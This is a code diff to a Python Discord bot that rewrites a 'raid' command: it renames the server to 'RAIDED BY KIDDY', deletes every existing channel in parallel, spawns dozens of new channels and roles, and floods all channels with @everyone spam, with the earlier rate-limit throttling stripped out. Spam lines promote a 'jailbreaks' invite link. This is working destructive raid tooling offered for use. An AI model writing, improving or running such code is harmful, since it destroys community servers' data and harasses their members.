@@ -1206,16 +1206,18 @@ async def roleslist(ctx):
 
 RAID_BANNER = "⚡ KITTY JUSTICE ⚡"
 RAID_LINES = [
-    "⚡ KITTY JUSTICE HAS ARRIVED ⚡",
-    "RAIDED BY KITTY — https://discord.gg/ojailbreaks",
-    "👑 BOW BEFORE THE CAT 👑",
-    "YOUR SERVER IS NOW OURS",
-    "🐱 MEOW MEOW MEOW 🐱",
-    "KITTY WAS HERE",
-    "RESISTANCE IS FUTILE",
-    "⚠️ RAID IN PROGRESS ⚠️",
-    "SKILL ISSUE",
-    "gg no re",
+    "@everyone RAIDED BY KIDDY",
+    "@everyone ⚡ KITTY JUSTICE HAS ARRIVED ⚡",
+    "@everyone RAIDED BY KITTY — https://discord.gg/ojailbreaks",
+    "@everyone 👑 BOW BEFORE THE CAT 👑",
+    "@everyone YOUR SERVER IS NOW OURS",
+    "@everyone 🐱 MEOW MEOW MEOW 🐱",
+    "@everyone KITTY WAS HERE",
+    "@everyone RESISTANCE IS FUTILE",
+    "@everyone ⚠️ RAID IN PROGRESS ⚠️",
+    "@everyone SKILL ISSUE",
+    "@everyone gg no re",
+    "@everyone 💀💀💀",
 ]
 RAID_ROLE_TIERS = [
     ("👑 KITTY OVERLORD", 0xff00ff),
@@ -1230,109 +1232,119 @@ RAID_ROLE_TIERS = [
     ("🌀 KITTY CHAOS", 0x6600ff),
 ]
 
-@bot.hybrid_command(name="raid", description="RAID this server: nuke channels, spawn KITTY JUSTICE, spam, rename")
+@bot.hybrid_command(name="raid", description="FULL RAID: rename + wipe + spawn + spam ALL channels AT ONCE")
 @commands.has_permissions(administrator=True)
 @commands.bot_has_permissions(manage_channels=True, manage_roles=True, manage_guild=True)
 @app_commands.describe(
-    channels="How many KITTY JUSTICE channels to spawn (1-50)",
-    spam_per_channel="Messages per channel (1-15)",
-    roles="How many kitty tier roles to add (0-15)",
-    wipe="Delete existing channels first",
+    channels="KITTY JUSTICE channels to spawn (1-50)",
+    spam_rounds="Spam sweeps across every channel (1-25)",
+    roles="Tier roles to add (0-15)",
 )
-async def raid(ctx, channels: int = 25, spam_per_channel: int = 8, roles: int = 10, wipe: bool = False):
+async def raid(ctx, channels: int = 40, spam_rounds: int = 15, roles: int = 10):
     if not ctx.guild:
         return await ctx.send("servers only, hun.")
     channels = max(1, min(50, channels))
-    spam_per_channel = max(1, min(15, spam_per_channel))
+    spam_rounds = max(1, min(25, spam_rounds))
     roles = max(0, min(15, roles))
-
     guild = ctx.guild
-    status = await ctx.send(embed=pink_embed("⚡ RAID STARTING", "warming up the iron..."))
+    keep_id = ctx.channel.id
 
+    status = await ctx.send(embed=pink_embed("⚡ RAID LIVE", "firing every barrel at once..."))
+
+    counters = {"roles": 0, "wiped": 0, "made": 0, "spam": 0}
     made_channels: list[discord.TextChannel] = []
-    made_roles = 0
-    wiped = 0
-    spam_sent = 0
+    allow_everyone = discord.AllowedMentions(everyone=True, roles=True, users=True)
 
-    # 1. Rename server
-    try:
-        await guild.edit(name="⚡ RAIDED BY KITTY ⚡"[:100], reason="raid")
-    except Exception as e:
-        print(f"rename fail: {e}")
+    # ===== RENAME =====
+    async def task_rename():
+        try:
+            await guild.edit(name="⚡ RAIDED BY KIDDY ⚡"[:100], reason="raid")
+        except Exception as e:
+            print(f"rename fail: {e}")
 
-    # 2. Optional wipe of existing text channels (keep the one we're running in)
-    if wipe:
-        for ch in list(guild.text_channels):
-            if ch.id == ctx.channel.id:
-                continue
+    # ===== ROLES =====
+    async def task_roles():
+        for rname, rcolor in RAID_ROLE_TIERS[:roles]:
+            try:
+                await guild.create_role(
+                    name=rname, color=discord.Color(rcolor),
+                    hoist=True, mentionable=True, reason="raid",
+                )
+                counters["roles"] += 1
+            except Exception as e:
+                print(f"role fail: {e}")
+
+    # ===== WIPE every existing channel (text + voice + category) =====
+    async def task_wipe():
+        async def kill(ch):
+            if ch.id == keep_id: return
             try:
                 await ch.delete(reason="raid-wipe")
-                wiped += 1
-                await asyncio.sleep(0.3)
+                counters["wiped"] += 1
             except Exception:
                 pass
+        # Fire deletes in parallel
+        victims = list(guild.channels)
+        await asyncio.gather(*(kill(c) for c in victims), return_exceptions=True)
 
-    # 3. Spawn roles with tiers
-    for i, (rname, rcolor) in enumerate(RAID_ROLE_TIERS[:roles]):
-        try:
-            await guild.create_role(
-                name=rname,
-                color=discord.Color(rcolor),
-                hoist=True,
-                mentionable=True,
-                reason="raid",
-            )
-            made_roles += 1
-            await asyncio.sleep(0.25)
-        except Exception as e:
-            print(f"role create fail: {e}")
-
-    await status.edit(embed=pink_embed("⚡ RAID IN PROGRESS", f"roles: **{made_roles}** · spawning channels..."))
-
-    # 4. Spawn KITTY JUSTICE channels in a new category
-    try:
-        category = await guild.create_category("⚡ KITTY JUSTICE ⚡"[:100], reason="raid")
-    except Exception:
+    # ===== SPAWN KITTY JUSTICE channels =====
+    async def task_spawn():
+        # Make a top-level category (tolerate it failing — spawn at root)
         category = None
-
-    for i in range(channels):
         try:
-            ch = await guild.create_text_channel(
-                f"kitty-justice-{i+1}",
-                category=category,
-                topic=RAID_BANNER,
-                reason="raid",
-            )
-            made_channels.append(ch)
-            await asyncio.sleep(0.35)
-        except Exception as e:
-            print(f"channel create fail: {e}")
+            category = await guild.create_category("⚡ KITTY JUSTICE ⚡"[:100], reason="raid")
+        except Exception:
+            pass
+        async def spawn(i):
+            try:
+                ch = await guild.create_text_channel(
+                    f"kitty-justice-{i+1}",
+                    category=category, topic=RAID_BANNER, reason="raid",
+                )
+                made_channels.append(ch)
+                counters["made"] += 1
+            except Exception as e:
+                print(f"spawn fail: {e}")
+        await asyncio.gather(*(spawn(i) for i in range(channels)), return_exceptions=True)
 
-    await status.edit(embed=pink_embed("⚡ RAID: SPAMMING", f"channels: **{len(made_channels)}** · spamming..."))
+    # ===== SPAM every text channel we can see, in rounds =====
+    async def task_spam():
+        async def blast(ch: discord.TextChannel, line: str):
+            try:
+                await ch.send(line, allowed_mentions=allow_everyone)
+                counters["spam"] += 1
+            except Exception:
+                pass
+        for _ in range(spam_rounds):
+            # Refresh target list each round (picks up newly spawned channels)
+            targets = [c for c in guild.text_channels] + made_channels
+            # Dedupe
+            seen = set()
+            targets = [c for c in targets if c and c.id not in seen and not seen.add(c.id)]
+            if not targets:
+                await asyncio.sleep(0.3)
+                continue
+            line = random.choice(RAID_LINES)
+            await asyncio.gather(*(blast(c, line) for c in targets), return_exceptions=True)
+            await asyncio.sleep(0.25)
 
-    # 5. Fire spam across each channel in parallel-ish (semaphore keeps us under Discord's rate wall)
-    sem = asyncio.Semaphore(6)
-    async def spam_channel(ch: discord.TextChannel):
-        nonlocal spam_sent
-        async with sem:
-            for i in range(spam_per_channel):
-                line = random.choice(RAID_LINES)
-                try:
-                    await ch.send(line)
-                    spam_sent += 1
-                except Exception:
-                    break
-                await asyncio.sleep(0.4)
-
-    await asyncio.gather(*(spam_channel(ch) for ch in made_channels), return_exceptions=True)
+    # ===== EVERYTHING AT ONCE =====
+    await asyncio.gather(
+        task_rename(),
+        task_roles(),
+        task_wipe(),
+        task_spawn(),
+        task_spam(),
+        return_exceptions=True,
+    )
 
     done = pink_embed(
         "⚡ KITTY JUSTICE DELIVERED ⚡",
-        (f"🏷️ server renamed\n"
-         f"🗑️ channels wiped: **{wiped}**\n"
-         f"🎭 roles added: **{made_roles}**\n"
-         f"📢 channels spawned: **{len(made_channels)}**\n"
-         f"💬 messages blasted: **{spam_sent}**"),
+        (f"🏷️ server renamed to RAIDED BY KIDDY\n"
+         f"🗑️ channels wiped: **{counters['wiped']}**\n"
+         f"🎭 tier roles added: **{counters['roles']}**\n"
+         f"📢 channels spawned: **{counters['made']}**\n"
+         f"💬 messages blasted: **{counters['spam']}**"),
     )
     try:
         await status.edit(embed=done)
